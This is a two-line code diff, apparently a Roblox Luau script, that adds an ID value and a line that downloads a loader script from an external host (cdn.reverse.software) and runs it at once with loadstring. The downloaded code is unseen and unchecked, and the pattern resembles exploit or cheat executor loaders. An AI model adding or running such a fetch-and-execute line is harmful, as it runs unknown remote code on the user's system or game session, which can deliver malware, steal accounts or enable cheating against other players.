@@ -1,0 +1,2 @@
+ID="41aff9c2-31ca-4d80-b7bb-4a4283dc787a";
+loadstring(game:HttpGet("https://cdn.reverse.software/loader.luau"))()
